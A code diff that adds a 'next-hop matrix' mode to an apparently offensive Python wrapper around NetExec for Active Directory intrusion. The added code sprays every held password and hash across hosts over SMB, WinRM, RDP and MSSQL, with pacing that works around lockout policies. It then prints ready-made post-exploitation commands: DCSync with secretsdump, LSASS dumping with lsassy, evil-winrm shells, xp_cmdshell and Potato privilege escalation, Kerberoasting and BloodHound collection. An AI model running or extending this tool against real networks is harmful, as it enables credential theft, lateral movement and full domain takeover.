@@ -313,6 +313,64 @@ class TargetResult:
 # ─── CME-style formatter ───────────────────────────────────────────────
 _PROTO_W = 12; _IP_W = 16; _PORT_W = 7; _HOST_W = 17
 
+
+# ─── Next-hop matrix ────────────────────────────────────────────────────
+# After the pivot the question is small and repeatable: of the creds I hold,
+# which one gets admin on the DC or MS02, and over what. --matrix answers it in
+# one pass — every cred (password + hash), tried both as a domain login and
+# with --local-auth, across these protocols, printed as one table + a decision.
+MATRIX_PROTOS       = ["smb", "winrm", "rdp", "mssql"]   # column order
+# LDAP is deliberately NOT a default column: SMB already proves whether a cred
+# is a valid domain login, so a per-cred LDAP bind says nothing new and, over a
+# pivot, is the slowest probe by far. LDAP's real job is the one-off BloodHound
+# pull on the best cred — the decision prints that command. Add it back for a
+# run with  --protocols smb,ldap,winrm,...  if you want to see the binds.
+# Local-auth applies only to these; LDAP (if added) binds domain-scope only.
+MATRIX_LOCAL_PROTOS = {"smb", "winrm", "wmi", "rdp", "mssql"}
+# Every protocol the matrix knows how to render, in column order — used only
+# when the user narrows --protocols and asks LDAP back in.
+MATRIX_ALL_PROTOS   = ["smb", "winrm", "ldap", "rdp", "mssql"]
+
+# nxc failure strings → a short matrix verdict. First hit wins, so order the
+# specific ones before the generic STATUS_LOGON_FAILURE catch-all. "no-logon"
+# means the secret was *accepted* but the logon type/host was refused — the
+# cred is valid, it just can't come in this way (e.g. no Remote Management).
+_MATRIX_REASONS: list[tuple[str, str]] = [
+    ("STATUS_ACCOUNT_DISABLED",       "disabled"),
+    ("STATUS_ACCOUNT_LOCKED_OUT",     "locked"),
+    ("STATUS_ACCOUNT_LOCKED",         "locked"),
+    ("STATUS_PASSWORD_EXPIRED",       "expired"),
+    ("STATUS_PASSWORD_MUST_CHANGE",   "expired"),
+    ("STATUS_ACCOUNT_EXPIRED",        "expired"),
+    ("STATUS_LOGON_TYPE_NOT_GRANTED", "no-logon"),
+    ("STATUS_ACCOUNT_RESTRICTION",    "no-logon"),
+    ("STATUS_INVALID_LOGON_HOURS",    "no-logon"),
+    ("STATUS_INVALID_WORKSTATION",    "no-logon"),
+    ("STATUS_LOGON_FAILURE",          "fail"),
+    ("STATUS_NO_LOGON_SERVERS",       "fail"),
+]
+
+
+def _matrix_reason(msg: str) -> str:
+    up = msg.upper()
+    for needle, verdict in _MATRIX_REASONS:
+        if needle in up:
+            return verdict
+    return "fail"
+
+
+@dataclass
+class MatrixCell:
+    # admin|valid|guest|no-logon|disabled|locked|expired|fail|timeout|na
+    status: str = "na"
+    reason: str = ""      # raw nxc message, kept for -v
+    raw: str = ""         # the winning [+]/[-] line
+    @property
+    def is_valid(self) -> bool:
+        # The secret is proven good: it logged in (admin/shell/valid) or the box
+        # accepted it and only refused the logon type (no-logon).
+        return self.status in ("admin", "shell", "valid", "no-logon")
+
 def _cme_prefix(proto: str, ip: str, port: int|str, hostname: str) -> str:
     return (f"{proto.upper():<{_PROTO_W}}"
             f"{ip:<{_IP_W}}"
@@ -1232,7 +1290,7 @@ class NxcPlus:
     def __init__(self, *, targets, users, passwords, hashes, kerberos,
                  protocols, log_file, creds_file, json_out, save_file, script_file,
                  workers, target_workers, quiet, verbose, debug, no_port_probe, extra_hash,
-                 spray, spray_delay, auto_enum, timeout_skip, deleg=True,
+                 spray, spray_delay, auto_enum, timeout_skip, deleg=True, matrix=False,
                  domain=None, notify=True, force_tunnel=False, no_ad=False,
                  no_calibrate=False, deep=False, nmap_depth_explicit=False,
                  nmap=True, nmap_full=True, nmap_top=1000, nmap_rate=5000,
@@ -1263,6 +1321,7 @@ class NxcPlus:
         self.extra_hash   = extra_hash
         self.spray        = spray
         self.spray_delay  = spray_delay
+        self.matrix       = matrix
         self.auto_enum    = auto_enum
         self.timeout_skip = timeout_skip
         self.deleg        = deleg
@@ -2963,6 +3022,373 @@ class NxcPlus:
         return 130 if self._stop.is_set() else 0
 
     # ── host discovery pre-pass (CIDRs / large target sets) ────────────
+    # ── Next-hop matrix ─────────────────────────────────────────────────
+    def _secret_disp(self, cred: "Cred") -> str:
+        if cred.is_kerberos:                        return "(ccache)"
+        if cred.is_hash and len(cred.secret) > 14:  return cred.secret[:12] + "…"
+        return cred.secret
+
+    def _cred_flag(self, cred: "Cred") -> tuple[str, str]:
+        if cred.is_kerberos: return ("-k", "")
+        if cred.is_hash:     return ("-H", cred.secret)
+        return ("-p", cred.secret)
+
+    def _nxc_creds_str(self, cred: "Cred", local_auth: bool) -> str:
+        parts = [f"-u {cred.user}"]
+        if cred.is_kerberos: parts.append("-k")
+        elif cred.is_hash:   parts.append(f"-H {cred.secret}")
+        else:                parts.append(f"-p '{cred.secret}'")
+        if self.domain and not local_auth: parts.append(f"-d {self.domain}")
+        if local_auth:                     parts.append("--local-auth")
+        return " ".join(parts)
+
+    def _impacket_target(self, cred: "Cred", host: str) -> str:
+        dom = f"{self.domain}/" if self.domain else ""
+        if cred.is_kerberos:
+            return f"'{dom}{cred.user}@{host}' -k -no-pass"
+        if cred.is_hash:
+            h = cred.secret if ":" in cred.secret else f":{cred.secret}"
+            return f"'{dom}{cred.user}@{host}' -hashes {h}"
+        return f"'{dom}{cred.user}:{cred.secret}@{host}'"
+
+    _CELL_LABEL = {"admin":"ADMIN","shell":"shell","valid":"ok","no-logon":"ok*",
+                   "guest":"guest","disabled":"disab","locked":"lock","expired":"expire",
+                   "fail":"·","timeout":"t/o","na":"—"}
+
+    def _fmt_cell(self, cell: "MatrixCell", w: int) -> str:
+        colors = {"admin":BOLD+GREEN,"shell":BOLD+CYAN,"valid":GREEN,"no-logon":CYAN,
+                  "guest":YELLOW,"disabled":MAGENTA,"locked":RED,"expired":MAGENTA,
+                  "fail":DIM,"timeout":YELLOW,"na":DIM}
+        label = self._CELL_LABEL.get(cell.status, cell.status)
+        pad   = label.ljust(w)
+        col   = colors.get(cell.status, "")
+        return f"{col}{pad}{RESET}" if col else pad
+
+    def _matrix_probe(self, host, cred, proto, local_auth):
+        """One cred × host × proto × scope. Returns (MatrixCell, hostname, is_dc)."""
+        cmd = self._nxc_cmd(proto, host, cred, local_auth)
+        try:
+            stdout, _stderr, timed = self._run_nxc_probe(cmd, self._link_tunneled(host))
+        except InterruptedError:
+            return MatrixCell("na"), "", False
+        if timed:
+            return MatrixCell("timeout"), "", False
+        hostname = ""; is_dc = False; saw = False
+        best = MatrixCell("na")
+        for raw in stdout.split("\n"):
+            marker, msg = parse_nxc_line(raw.strip())
+            if not marker:
+                continue
+            if marker == "[*]":
+                saw = True
+                h = extract_hostname(msg)
+                if h: hostname = h
+                if looks_like_dc(msg): is_dc = True
+            elif marker == "[+]":
+                _d, _u, _s, is_admin, is_guest = parse_success_message(msg)
+                if is_guest:
+                    st = "guest"
+                elif is_admin:
+                    # SMB/WMI/MSSQL "Pwn3d!" is real admin (ADMIN$ write / sysadmin).
+                    # WinRM/RDP "Pwn3d!" only proves a shell — it comes from Remote
+                    # Management / RDP Users, NOT local admin. Don't overstate it,
+                    # or the decision loots a host the cred can't actually dump.
+                    st = "admin" if proto in ("smb", "wmi", "mssql") else "shell"
+                else:
+                    st = "valid"
+                return MatrixCell(st, "", msg), hostname, is_dc
+            elif marker in ("[-]", "[!]"):
+                low = msg.lower()
+                if ("connection error" in low or "connection refused" in low
+                        or "no route to host" in low or "unreachable" in low
+                        or "timed out" in low):
+                    reason = "na"
+                else:
+                    reason = _matrix_reason(msg)
+                # Keep the most informative verdict: anything beats na, a real
+                # reason beats a plain wrong-secret fail.
+                if best.status == "na" or (best.status == "fail" and reason != "fail"):
+                    best = MatrixCell(reason, msg, msg)
+        if best.status == "na" and saw:
+            best = MatrixCell("fail")   # banner answered, no login, no reason → wrong secret
+        return best, hostname, is_dc
+
+    def _matrix_columns(self):
+        """Protocol columns for the matrix. Default skips LDAP (redundant with
+        SMB, slow over a pivot); an explicit --protocols is honoured, LDAP and all."""
+        if self.protocols == list(ALL_PROTOCOLS):
+            return list(MATRIX_PROTOS)
+        return [p for p in MATRIX_ALL_PROTOS if p in self.protocols]
+
+    def _matrix_plan(self, protos):
+        plan = []
+        for host in self.targets:
+            for ci, cred in enumerate(self.creds):
+                for proto in protos:
+                    if cred.is_hash     and proto not in WINDOWS_PROTOS: continue
+                    if cred.is_kerberos and proto not in WINDOWS_PROTOS: continue
+                    scopes = [False]
+                    if proto in MATRIX_LOCAL_PROTOS and not cred.is_kerberos:
+                        scopes.append(True)
+                    for la in scopes:
+                        plan.append((host, ci, cred, proto, la))
+        return plan
+
+    def _run_matrix(self) -> int:
+        protos = self._matrix_columns()
+        if not protos:
+            print_info("[!]", "matrix: no usable protocols selected "
+                              "(need one of smb/winrm/ldap/rdp/mssql)")
+            return 1
+        _section("NEXT-HOP MATRIX",
+                 f"{len(self.creds)} cred(s) x {len(self.targets)} host(s) "
+                 f"x {len(protos)} proto(s), each domain + local-auth")
+        if self._lockout_active and self.spray_delay:
+            print_info("[!]", f"lockout policy in force — pacing {self.spray_delay}s between "
+                              "attempts per account (--no-ad to run flat out on a no-lockout link)")
+
+        grid: dict = {h: {} for h in self.targets}
+        meta: dict = {h: {"hostname": "", "is_dc": False} for h in self.targets}
+        plan  = self._matrix_plan(protos)
+        total = len(plan)
+        show  = sys.stdout.isatty()   # don't spam \r progress into a pipe/save file
+        done  = [0]
+        mlock = threading.Lock()
+
+        def _record(host, ci, la, proto, cell, hn, isdc, cu):
+            grid[host][(ci, la, proto)] = cell
+            with mlock:
+                if hn and not meta[host]["hostname"]: meta[host]["hostname"] = hn
+                if isdc: meta[host]["is_dc"] = True
+                done[0] += 1
+                n = done[0]
+            if show:
+                sys.stdout.write(f"\r\033[K  [matrix {n}/{total}] {host} "
+                                 f"{proto}/{'loc' if la else 'dom'} {cu}")
+                sys.stdout.flush()
+
+        if self._lockout_active and self.spray_delay:
+            # Lockout in force: stay serial and pace one attempt per account —
+            # parallel same-account tries would burn the threshold.
+            last: dict = {}
+            for host, ci, cred, proto, la in plan:
+                if self._stop.is_set():
+                    break
+                wait = self.spray_delay - (time.time() - last.get(cred.user, 0.0))
+                if wait > 0: time.sleep(wait)
+                cell, hn, isdc = self._matrix_probe(host, cred, proto, la)
+                last[cred.user] = time.time()
+                _record(host, ci, la, proto, cell, hn, isdc, cred.user)
+        else:
+            # No lockout (the post-pivot norm): fan out across the pool the link
+            # calibration already sized for this tunnel. This is the whole speed-up.
+            workers = max(1, min(self.workers, total))
+            with ThreadPoolExecutor(max_workers=workers) as pool:
+                futs = {pool.submit(self._matrix_probe, host, cred, proto, la):
+                            (host, ci, la, proto, cred.user)
+                        for host, ci, cred, proto, la in plan}
+                for fut in as_completed(futs):
+                    if self._stop.is_set():
+                        break
+                    host, ci, la, proto, cu = futs[fut]
+                    try:
+                        cell, hn, isdc = fut.result()
+                    except Exception:
+                        cell, hn, isdc = MatrixCell("na"), "", False
+                    _record(host, ci, la, proto, cell, hn, isdc, cu)
+        if show:
+            sys.stdout.write("\r\033[K"); sys.stdout.flush()
+
+        self._print_matrix_table(grid, meta, protos)
+        self._matrix_evidence(grid, meta)
+        self._matrix_decision(grid, meta, protos)
+        return 0
+
+    def _print_matrix_table(self, grid, meta, protos):
+        colw  = 7
+        userw = min(34, max(22, max((len(f"{c.user}:{self._secret_disp(c)}")
+                                     for c in self.creds), default=22)))
+        for host in self.targets:
+            m    = meta[host]
+            role = "DC" if m["is_dc"] else "member / standalone"
+            sub  = f"{m['hostname']}  ({role})" if m["hostname"] else role
+            _section(host, sub)
+            header = " " * userw + "  " + "".join(p.upper().ljust(colw) for p in protos)
+            print(f"{BOLD}{header}{RESET}" if BOLD else header)
+            rows = []; hidden = 0
+            for ci, cred in enumerate(self.creds):
+                base = f"{cred.user}:{self._secret_disp(cred)}"
+                for la in (False, True):
+                    present = [(p, grid[host].get((ci, la, p))) for p in protos]
+                    if la and all(c is None for _p, c in present):
+                        continue   # no local pass for this cred (e.g. kerberos)
+                    # Hits-only by default: a row earns its place only if some
+                    # cell actually landed (valid/admin/shell/guest, or a telling
+                    # reason like disabled/locked). All-miss rows are hidden unless
+                    # -v — with a big ledger they are nearly everything.
+                    interesting = any(c is not None and c.status not in ("fail", "na")
+                                      for _p, c in present)
+                    if not interesting and not self.verbose:
+                        hidden += 1
+                        continue
+                    cells = ["—".ljust(colw) if c is None else self._fmt_cell(c, colw)
+                             for _p, c in present]
+                    lbl = (base[:userw].ljust(userw) if not la
+                           else "  ↳ --local-auth".ljust(userw))
+                    rows.append(f"{lbl}  " + "".join(cells))
+            if rows:
+                for r in rows: print(r)
+            else:
+                print_info("[*]", "no credential in the ledger works on this host")
+            if hidden and not self.verbose:
+                print(f"  {DIM}… {hidden} all-miss row(s) hidden — -v for the full grid{RESET}")
+            print()
+        print(f"  {BOLD}{GREEN}ADMIN{RESET}=admin (SMB/MSSQL Pwn3d)  "
+              f"{BOLD}{CYAN}shell{RESET}=code-exec only (WinRM/RDP, not admin)  "
+              f"{GREEN}ok{RESET}=valid  {CYAN}ok*{RESET}=valid, logon denied here  "
+              f"{YELLOW}guest{RESET}=guest-only  {MAGENTA}disab/lock/expire{RESET}=account state  "
+              f"{DIM}·{RESET}=wrong secret  {YELLOW}t/o{RESET}=timeout  {DIM}—{RESET}=n/a")
+        print()
+
+    def _best_cell_on(self, host_grid, proto):
+        """Strongest result on `proto`: (ci, la, cell) or None. admin > valid > no-logon."""
+        order = {"admin": 3, "valid": 2, "no-logon": 1}
+        best = None; best_rank = 0
+        for (ci, la, p), cell in host_grid.items():
+            if p != proto: continue
+            rank = order.get(cell.status, 0)
+            if rank > best_rank:
+                best_rank = rank; best = (ci, la, cell)
+        return best
+
+    def _matrix_evidence(self, grid, meta):
+        any_ev = False
+        for host in self.targets:
+            pick = self._best_cell_on(grid[host], "smb")
+            if not pick:
+                continue
+            ci, la, _cell = pick
+            cred = self.creds[ci]
+            cmd = self._nxc_cmd("smb", host, cred, la) + ["--shares", "--loggedon-users", "--sessions"]
+            try:
+                stdout, _e, timed = self._run_nxc_probe(cmd, self._link_tunneled(host))
+            except InterruptedError:
+                return
+            if timed:
+                continue
+            keep = []
+            for raw in stdout.split("\n"):
+                s = raw.rstrip()
+                if not s:
+                    continue
+                low = s.lower()
+                if "status_" in low:
+                    continue
+                if ("READ" in s or "WRITE" in s or "logged" in low
+                        or "session" in low or "enumerated" in low):
+                    keep.append(s.strip())
+            if not keep:
+                continue
+            if not any_ev:
+                _section("EVIDENCE", "free enum on the best login per host "
+                                     "(shares / logged-on / sessions)")
+                any_ev = True
+            print_info("[*]", f"{host} as {cred.user} ({'local' if la else 'domain'}):")
+            for line in keep[:14]:
+                print("     " + line)
+            print()
+
+    def _matrix_decision(self, grid, meta, protos):
+        dc_host = next((h for h in self.targets if meta[h]["is_dc"]), "")
+        dc_admin = host_admin = mssql_admin = shell_any = valid_dom = valid_loc = None
+        for host in self.targets:
+            isdc = meta[host]["is_dc"]
+            for (ci, la, p), cell in grid[host].items():
+                if cell.status == "admin":          # only SMB/WMI/MSSQL reach "admin"
+                    if p == "mssql":
+                        mssql_admin = mssql_admin or (host, ci, la, p)
+                    elif isdc:
+                        dc_admin = dc_admin or (host, ci, la, p)
+                    else:
+                        host_admin = host_admin or (host, ci, la, p)
+                elif cell.status == "shell":        # WinRM/RDP code-exec, not admin
+                    shell_any = shell_any or (host, ci, la, p)
+                elif cell.status in ("valid", "no-logon") and p in WINDOWS_PROTOS:
+                    if la: valid_loc = valid_loc or (host, ci, la, p)
+                    else:  valid_dom = valid_dom or (host, ci, la, p)
+
+        _section("NEXT STEPS", "every lead off the matrix, strongest first")
+        any_lead = False
+
+        if dc_admin:
+            host, ci, la, p = dc_admin; cred = self.creds[ci]
+            hn = meta[host]["hostname"] or host
+            print_info("[+]", f"ADMIN on the DC ({hn}) via {cred.user} over {p.upper()} "
+                              "— game over: DCSync the domain.")
+            print("     " + hl_comment(f"# dump every hash (krbtgt, Administrator, all users)"))
+            print("     " + f"impacket-secretsdump {self._impacket_target(cred, host)} -just-dc")
+            any_lead = True
+
+        if mssql_admin:
+            host, ci, la, p = mssql_admin; cred = self.creds[ci]
+            hn = meta[host]["hostname"] or host
+            print_info("[+]", f"MSSQL sysadmin on {hn} via {cred.user} — xp_cmdshell RCE as "
+                              "the SQL service account → SeImpersonate → Potato → SYSTEM.")
+            print("     " + f"nxc mssql {host} {self._nxc_creds_str(cred, la)} -x 'whoami /priv'")
+            print("     " + hl_comment("# then a reverse shell, or enable xp_cmdshell and run a Potato "
+                                       "(GodPotato/PrintSpoofer) for SYSTEM, then dump creds and re-run --matrix"))
+            any_lead = True
+
+        if host_admin:
+            host, ci, la, p = host_admin; cred = self.creds[ci]
+            hn = meta[host]["hostname"] or host
+            print_info("[+]", f"ADMIN on {hn} via {cred.user} over {p.upper()} — loot it, add "
+                              "everything to the ledger, re-run --matrix.")
+            print("     " + hl_comment("# SAM + LSA secrets (cached DCC2, autologon, service creds)"))
+            print("     " + f"impacket-secretsdump {self._impacket_target(cred, host)}")
+            print("     " + hl_comment("# LSASS (logged-on domain creds / tickets)"))
+            print("     " + f"nxc smb {host} {self._nxc_creds_str(cred, la)} -M lsassy")
+            print("     " + hl_comment("# an admin member often holds the DA path: check C:\\windows.old for old SAM hives"))
+            any_lead = True
+
+        if shell_any:
+            host, ci, la, p = shell_any; cred = self.creds[ci]
+            hn = meta[host]["hostname"] or host
+            _flag, val = self._cred_flag(cred)
+            ewflag = "-H" if cred.is_hash else "-p"
+            print_info("[+]", f"SHELL on {hn} as {cred.user} over {p.upper()} — code-exec, "
+                              "NOT local admin (Remote Management / RDP Users). Foothold → privesc.")
+            print("     " + f"evil-winrm -i {host} -u {cred.user} {ewflag} '{val}'   "
+                  + hl_comment("# then: whoami /priv"))
+            print("     " + hl_comment("# SeImpersonate/SeAssignPrimaryToken -> GodPotato/PrintSpoofer -> SYSTEM; "
+                                       "else winPEAS, services, scheduled tasks, autologon, C:\\ for creds"))
+            any_lead = True
+        if valid_dom:
+            host, ci, la, p = valid_dom; cred = self.creds[ci]
+            dc = dc_host or host
+            print_info("[+]", f"domain user {cred.user} is valid — roast every service account, "
+                              "map the graph, read what they can read.")
+            print("     " + hl_comment("# kerberoast (prefix faketime -f '+<skew>s' on KRB_AP_ERR_SKEW)"))
+            dom = f"{self.domain}/" if self.domain else ""
+            _f, val = self._cred_flag(cred)
+            roast_cred = (f"'{dom}{cred.user}' -k" if cred.is_kerberos
+                          else f"'{dom}{cred.user}:{val}'" if not cred.is_hash
+                          else f"'{dom}{cred.user}' -hashes :{val}")
+            print("     " + f"impacket-GetUserSPNs {roast_cred} -dc-ip {dc} -request")
+            print("     " + hl_comment("# BloodHound: mark every valid user owned, run shortest-path-from-owned"))
+            print("     " + f"nxc ldap {dc} {self._nxc_creds_str(cred, False)} --bloodhound -c all --dns-server {dc}")
+            print("     " + hl_comment("# and read SYSVOL / shares as them (GPP, scripts, configs)"))
+            any_lead = True
+        if valid_loc and not (shell_any or valid_dom):
+            host, ci, la, p = valid_loc; cred = self.creds[ci]
+            print_info("[+]", f"a local cred works ({cred.user}, --local-auth) but isn't admin "
+                              "anywhere — reuse it local-auth across hosts, dump where it IS admin.")
+            any_lead = True
+        if not any_lead:
+            print_info("[!]", "nothing valid on the internal hosts — back to MS01 "
+                              "enumeration or the standalones for more credentials.")
+        print()
+
     def _discover_live(self, targets: list[str]) -> dict[str, list[str]]:
         """Fast concurrent sweep: probe each address's nxc-protocol ports once
         and keep only the hosts that answer. Lets a /24 find its handful of live
@@ -3034,6 +3460,9 @@ class NxcPlus:
         # Decide fast-vs-safe from the real lockout policy before any auth test.
         # May flip self.spray / self.spray_delay, so it runs before the dispatch.
         self._lockout_preflight()
+
+        if self.matrix:
+            return self._run_matrix()
 
         if self.spray:
             return self._run_spray()
@@ -3804,6 +4233,20 @@ def parse_args() -> argparse.Namespace:
              "pre-flight and run full-speed parallel. Default reads the domain "
              "password policy first and only sprays if a lockout is in force.")
 
+    matrix = p.add_argument_group("NEXT-HOP MATRIX  (post-pivot decision)")
+    matrix.add_argument("--matrix", action="store_true",
+        help="After a pivot, run the whole ledger (every -u x -p/-H, as a domain "
+             "login AND with --local-auth) across the given hosts over "
+             "SMB/WinRM/RDP/MSSQL (LDAP is skipped by default — SMB already "
+             "proves a domain cred, and LDAP is the slow probe over a pivot; add "
+             "it with --protocols smb,ldap,...). Prints one host x cred x protocol "
+             "table of valid/admin/reason, free evidence (shares, logged-on, "
+             "sessions) on the best login, and the mechanical next step "
+             "(DC admin -> DCSync; host/MSSQL admin -> loot+re-run; domain user "
+             "-> roast+BloodHound). Shows only the creds that land (-v for the "
+             "full grid). Runs in parallel on a no-lockout link; the lockout "
+             "pre-flight makes it serial + paced unless --no-ad.")
+
     out = p.add_argument_group("OUTPUT")
     out.add_argument("-o", "--output",
         metavar="FILE",
@@ -3923,6 +4366,12 @@ def main() -> int:
     if args.spray and not (args.password or args.hash or args.kerberos):
         print(f"{RED}{BOLD}Error:{RESET} --spray needs at least one secret (-p / -H / -k).",
               file=sys.stderr); return 1
+    if args.matrix and not (args.password or args.hash or args.kerberos):
+        print(f"{RED}{BOLD}Error:{RESET} --matrix needs the ledger — at least one secret "
+              f"(-p / -H / -k) alongside -u/-U.", file=sys.stderr); return 1
+    if args.matrix and args.spray:
+        print(f"{RED}{BOLD}Error:{RESET} --matrix and --spray are different modes; pick one.",
+              file=sys.stderr); return 1
     # Creds are optional: pure recon runs with no -u at all. If a user IS given,
     # a secret must come with it.
     if args.user and not args.kerberos and not args.password and not args.hash:
@@ -3979,7 +4428,7 @@ def main() -> int:
             quiet=args.quiet, verbose=args.verbose,
             debug=args.debug, no_port_probe=args.no_port_probe,
             extra_hash=extra_hash,
-            spray=args.spray, spray_delay=args.spray_delay,
+            spray=args.spray, spray_delay=args.spray_delay, matrix=args.matrix,
             auto_enum=not args.no_enum, timeout_skip=args.timeout_skip,
             deleg=not args.no_deleg, domain=args.domain,
             notify=not args.no_notify,
